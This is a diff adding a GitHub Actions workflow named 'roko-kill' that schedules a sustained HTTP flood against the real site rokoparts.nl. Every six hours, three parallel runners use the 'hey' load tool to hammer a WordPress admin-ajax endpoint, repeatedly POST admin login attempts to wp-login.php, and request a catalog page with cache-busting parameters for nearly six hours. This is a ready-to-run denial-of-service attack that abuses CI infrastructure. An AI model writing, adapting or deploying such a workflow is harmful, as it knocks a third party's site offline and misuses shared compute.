@@ -1,0 +1,40 @@
+name: roko-kill
+
+on:
+  schedule:
+    - cron: "0 */6 * * *"
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 355
+    strategy:
+      fail-fast: false
+      matrix:
+        worker: [1, 2, 3]
+    steps:
+      - name: install hey
+        run: |
+          curl -sL https://github.com/rakyll/hey/releases/latest/download/hey_linux_amd64 -o hey
+          chmod +x hey
+          ./hey -h > /dev/null && echo "hey ok"
+      - name: run
+        run: |
+          end=$((SECONDS+20700))
+          n=0
+          while [ $SECONDS -lt $end ]; do
+            n=$((n+1))
+            echo "=== цикъл $n ==="
+            ./hey -q 100 -z 60s -c 200 -disable-keepalive -disable-compression \
+              -m POST -d "step=brand" \
+              "https://rokoparts.nl/wp-admin/admin-ajax.php?action=oo24_vs_list" || true
+            ./hey -q 60 -z 30s -c 150 -disable-keepalive \
+              -m POST -d "log=admin&pwd=x&wp-submit=Log+In&testcookie=1" \
+              "https://rokoparts.nl/wp-login.php" || true
+            ./hey -q 40 -z 30s -c 100 -disable-keepalive \
+              "https://rokoparts.nl/?oo24_live_catalog=1&category=100030&cb=$RANDOM" || true
+          done
